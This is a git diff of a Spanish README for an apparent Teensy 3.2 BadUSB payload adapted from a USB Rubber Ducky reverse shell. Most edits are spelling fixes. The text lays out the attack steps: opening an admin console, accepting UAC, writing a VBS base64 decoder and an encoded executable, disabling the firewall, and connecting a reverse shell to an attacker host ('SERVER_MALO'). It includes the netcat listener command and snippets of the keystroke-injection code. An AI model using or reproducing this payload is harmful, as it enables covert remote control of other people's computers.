@@ -1,22 +1,23 @@
-##¿Que hace?
+##¿Qué hace?
 1. Abre una consola como administrador
 1. Crea una script para convertir código de base64 ASCII a binario.
-1. Crea un archivo de texto ASCII con el codigo en base64 para crear shell reversa.
+1. Crea un archivo de texto ASCII con el código en base64 para crear shell reversa.
 1. Convierte el segundo archivo a ejecutable con el primer script.
 1. Desactiva el firewall.
-1. Ejecuta la shell reversa con los parametros HOST y PUERTO indicados.
+1. Ejecuta la shell reversa con los parámetros HOST y PUERTO indicados. 
+
+##Créditos:
+* Plantilla Base: [H3LL0WORLD](https://www.facebook.com/HolaMundo.YT/)
+* Autor [versión para USB Rubber Ducky](https://github.com/hak5darren/USB-Rubber-Ducky/wiki/Payload---reverse-shell): Darren Kitchen.
+* Versión para Teensy 3.2 y mejoras: [H3LL0WORLD](https://www.facebook.com/HolaMundo.YT/)
 
 ##Requisitos
 * Ip y puertos a la espera de la shell inversa.
 ``nc -l -p PUERTO``
 
-##Creditos:
-* Autor [versión para USB Rubber Ducky](https://github.com/hak5darren/USB-Rubber-Ducky/wiki/Payload---reverse-shell): Darren Kitchen.
-* Version para Teensy 3.2 y mejoras: [H3LL0WORLD](https://www.facebook.com/HolaMundo.YT/)
-
 ##Uso
 1. Poner el código en la función payload al final de la [plantilla base](https://github.com/H3LL0WORLD/Teensy-Plantilla-Base).
-1. Modificar las variable 'SERVER_MALO' con la IP y el PUERTO que obtendrá la shell reversa.
+1. Modificar las variables 'SERVER_MALO' con la IP y el PUERTO que obtendrá la shell reversa.
 1. Compilar y ejecutar.
 
 ```
@@ -39,12 +40,12 @@ delay (ds * 4);
 // Seleccionar si
 ALT(S);
 delay(ds*2);
-// Enviar un enter por si tiene desactivado el uac no intervenir con el codigo
+// Enviar un enter por si tiene desactivado el uac no intervenir con el código
 Enter();
 // Darle algo de tiempo a la consola de comandos para aparecer
 delay(ds);
 
-// Eliminar su existe el decovder.vbs
+// Eliminar si existe el decoder.vbs
 Escribir("if exist \"C:\\decoder.vbs\" ( del /q C:\\decoder.vbs )");
 
 // Comenzar a escribir el script decoder.vbs
@@ -59,7 +60,7 @@ Escribir("Set binaryStream = CreateObject(\"ADODB.Stream\"):binaryStream.Type = 
 CTRL(C);
 delay(ds);
 
-// Eliminar el codigo del ejecutable si existe
+// Eliminar el código del ejecutable si existe
 Escribir("if exist \"C:\\reverse.txt\" ( del /q C:\\reverse.txt )");
 
 // Escribir el ejecutable codificado
